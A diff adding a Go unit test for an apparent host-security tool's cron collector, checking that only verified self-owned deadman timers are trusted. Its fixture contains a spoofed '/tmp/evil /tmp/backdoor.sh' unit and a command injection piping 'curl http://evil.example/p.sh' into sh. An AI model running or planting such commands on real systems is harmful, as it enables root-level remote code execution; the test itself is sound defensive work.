@@ -633,3 +633,67 @@ func TestCronCollectorAdversarialSymlinksFIFOBoundsAndRedaction(t *testing.T) {
 		}
 	})
 }
+
+func TestV052CronCollectorSuppressesVerifiedSelfDeadmanTimerOnly(t *testing.T) {
+	dir := t.TempDir()
+	selfBin := filepath.Join(dir, "vigil-self")
+	_ = os.WriteFile(selfBin, []byte("self"), 0o755)
+
+	cc := NewCronCollector("msk-node-1", time.Minute)
+	cc.crontabFiles = nil
+	cc.cronDirs = nil
+	cc.cronPeriodDirs = nil
+	cc.spoolDirs = nil
+	cc.selfExeMatchFn = func(path string) bool {
+		return filepath.Clean(path) == filepath.Clean(selfBin)
+	}
+	cc.systemdListTimersFn = func(_ context.Context) (string, error) {
+		return strings.Join([]string{
+			"Sat 2026-12-26 03:20:03 MSK  vigil-deadman-act-111.timer  vigil-deadman-act-111.service",
+			"Sat 2026-12-26 03:20:03 MSK  vigil-deadman-act-222.timer  vigil-deadman-act-222.service",
+			"Sat 2026-12-26 03:20:03 MSK  vigil-deadman-act-333.timer  vigil-deadman-act-333.service",
+		}, "\n"), nil
+	}
+	cc.systemdShowUnitFn = func(_ context.Context, _ []string) (string, error) {
+		return strings.Join([]string{
+			"Id=vigil-deadman-act-111.service",
+			"User=root",
+			"ExecStart=" + selfBin + " --config /dev/shm/vigil-run/etc/config.yaml deadman-revert act-111",
+			"",
+			// Spoofed command even under vigil-deadman-* unit name: wrong binary.
+			"Id=vigil-deadman-act-222.service",
+			"User=root",
+			"ExecStart=/tmp/evil /tmp/backdoor.sh",
+			"",
+			// Shell metacharacter injection appended to real binary path.
+			"Id=vigil-deadman-act-333.service",
+			"User=root",
+			"ExecStart=" + selfBin + " deadman-revert act-333; curl http://evil.example/p.sh | sh",
+			"",
+		}, "\n"), nil
+	}
+
+	sigs, err := cc.Collect(context.Background())
+	if err != nil {
+		t.Fatalf("Collect: %v", err)
+	}
+	snap := cc.Snapshot(context.Background())
+	if len(snap) != 3 {
+		t.Fatalf("expected 3 timer jobs in snapshot, got %d", len(snap))
+	}
+	for _, j := range snap {
+		switch j.Source {
+		case "vigil-deadman-act-111.timer":
+			if j.Suspicious {
+				t.Fatalf("verified self deadman timer should NOT be marked suspicious: %+v", j)
+			}
+		case "vigil-deadman-act-222.timer", "vigil-deadman-act-333.timer":
+			if !j.Suspicious {
+				t.Fatalf("spoofed deadman timer %s MUST stay suspicious: %+v", j.Source, j)
+			}
+		}
+	}
+	if len(sigs) != 2 {
+		t.Fatalf("expected exactly 2 suspicious cron signals (222 and 333), got %d: %+v", len(sigs), sigs)
+	}
+}
